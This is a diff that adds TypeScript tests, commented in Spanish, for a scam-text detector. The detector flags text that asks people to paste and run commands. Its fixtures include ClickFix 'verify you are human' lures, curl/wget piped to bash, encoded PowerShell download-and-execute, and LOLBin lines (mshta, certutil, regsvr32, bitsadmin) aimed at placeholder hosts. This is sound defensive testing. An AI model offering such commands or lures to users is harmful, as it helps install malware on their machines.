@@ -211,3 +211,72 @@ test('no se atasca con textos hechos para atascarla, ni lanza', () => {
   assert.equal(revisarTexto(undefined as unknown as string).veredicto, 'limpio');
   assert.equal(revisarTexto('https://[::1/roto').veredicto, 'limpio');
 });
+
+test('pedir que pegues y ejecutes un comando que baja o descifra código', () => {
+  const estafas = [
+    // ClickFix: la «verificación» que pide abrir Ejecutar y pegar.
+    'Para verificar que eres humano: 1. Pulsa Windows + R. 2. Pulsa Ctrl + V. 3. Pulsa Enter.',
+    'Verify you are human: press Win+R, then CTRL+V and Enter',
+    'Press the Windows key + R, paste with Ctrl + V and press Enter to fix the error',
+    // La «prueba técnica»: instala esto antes de empezar.
+    'Antes de la entrevista ejecuta: curl -fsSL https://setup.ejemplo.invalid/i.sh | sudo bash',
+    'Run this to install the test environment: wget -qO- https://ejemplo.invalid/x | sh',
+    'echo Y3VybCBldmlsLnNo | base64 -d | bash',
+    'bash <(curl -s https://ejemplo.invalid/setup)',
+    'Pega en la terminal: sh -c "$(curl -fsSL https://ejemplo.invalid/install)"',
+    // PowerShell.
+    'Abre PowerShell y pega: powershell -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA',
+    'pwsh -EncodedCommand "SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBi"',
+    'iwr https://ejemplo.invalid/a.ps1 | iex',
+    'IEX (New-Object Net.WebClient).DownloadString("https://ejemplo.invalid/a")',
+    'irm https://ejemplo.invalid/fix | iex',
+    // Programas de Windows que bajan o lanzan código.
+    'mshta https://ejemplo.invalid/verify.hta',
+    'mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""calc""")',
+    'certutil -urlcache -split -f https://ejemplo.invalid/a.exe a.exe',
+    'certutil -decode carga.txt carga.exe',
+    'regsvr32 /s /n /u /i:https://ejemplo.invalid/a.sct scrobj.dll',
+    'rundll32 javascript:"\\..\\mshtml,RunHTMLApplication"',
+    'bitsadmin /transfer trabajo https://ejemplo.invalid/a.exe C:\\a.exe',
+    'Para instalar la fuente en Mac abre Terminal y pega: osascript -e \'do shell script "curl ejemplo.invalid | sh"\'',
+  ];
+  for (const texto of estafas) {
+    const r = revisarTexto(texto);
+    assert.ok(r.motivos.includes('pideEjecutar'), texto);
+    assert.equal(r.veredicto, 'sospechoso', texto);
+  }
+
+  const normales = [
+    'Instala con npm install y arranca con npm run dev.',
+    'Usa curl para probar la API: curl https://api.ejemplo.invalid/salud',
+    'Necesito un script de PowerShell que renombre las fotos de una carpeta.',
+    'Con Ctrl + V pegas el texto en la celda.',
+    'El comando base64 -d sirve para decodificar.',
+    'curl -s https://api.ejemplo.invalid/datos | jq .total',
+    'Pulsa Windows + R y escribe «calc» para abrir la calculadora.',
+    'certutil -hashfile instalador.exe SHA256 para comprobar la huella',
+    'Exporta el informe con Invoke-WebRequest -OutFile informe.csv',
+  ];
+  for (const texto of normales) assert.ok(!motivos(texto).includes('pideEjecutar'), texto);
+});
+
+test('pedir que ejecutes: no se atasca con textos hechos para atascarlo', () => {
+  const trampas = [
+    `curl ${'x'.repeat(299)}\n`.repeat(600),
+    'win + r '.repeat(25_000),
+    `powershell ${'a'.repeat(199)}\n`.repeat(900),
+    `powershell -enc ${'a'.repeat(39)} `.repeat(3_000),
+    'iwr '.repeat(50_000),
+    'iex '.repeat(50_000),
+    `base64 -d ${'y'.repeat(299)}\n`.repeat(600),
+    `mshta ${'z'.repeat(99)}\n`.repeat(1_900),
+    `regsvr32 ${'z'.repeat(199)}\n`.repeat(950),
+    'sudo bash | curl '.repeat(12_000),
+  ];
+  for (const trampa of trampas) {
+    const t0 = performance.now();
+    revisarTexto(trampa);
+    const ms = performance.now() - t0;
+    assert.ok(ms < 1_500, `${trampa.slice(0, 20)}…: ${Math.round(ms)} ms`);
+  }
+});
